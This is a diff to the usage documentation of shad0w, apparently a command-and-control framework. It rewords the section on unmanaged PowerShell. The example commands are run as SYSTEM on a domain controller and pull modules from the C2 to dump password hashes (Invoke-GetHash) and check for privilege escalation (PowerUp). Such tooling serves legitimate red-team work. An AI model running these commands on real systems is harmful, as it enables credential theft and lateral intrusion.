@@ -393,22 +393,34 @@ Using the `server` and `listen` arguments, it is possible to create much more co
 
 ### Unmanaged PowerShell
 
-There is also support for unmanaged PowerShell execution. It is handled via the psh command. The usage is very flexible and allows you to perform a wide range of actions.
+Use `psh` for unmanaged PowerShell execution. This option is very flexible and allows you to perform a wide range of actions.
 
-Using the -c flag will execute a single powershell query.
+Use the -c flag to execute a single PowerShell query.
 
+```
 shad0w(SYSTEM@DC01) ≫ psh -c Write-Output $PSversionTable
+```
 
-It's also possible to use modules. To list the currently available modules you can use the -l flag. Modules can be added by placing them in the scripts directory and rebuilding shad0w.
+[screenshot]
 
+Use the -l flag to list the currently available modules. Modules can be added by placing them in the scripts directory and rebuilding shad0w.
+
+```
 shad0w(SYSTEM@DC01) ≫ psh -l
+```
 
-To import a module (or modules) you need to use the -m flag. This will host the modules on a random path on the C2, it will then be downloaded and invoked before the command given via -c is executed.
+[screenshot]
 
+Use the -m flag to import modules. This will host the modules on a random path on the C2. It will then be downloaded and invoked before the command given via -c is executed.
+
+```
 shad0w(SYSTEM@DC01) ≫ psh -m GetHash -c Invoke-GetHash
 shad0w(SYSTEM@DC01) ≫ psh -m GetHash,PowerUp -c Invoke-AllChecks; Invoke-GetHash
+```
 
-You can get infomation about a modules using the -i flag.
+[screenshot]
+
+Use the -i flag to get information about modules.
 
 ### .NET Enumeration
 
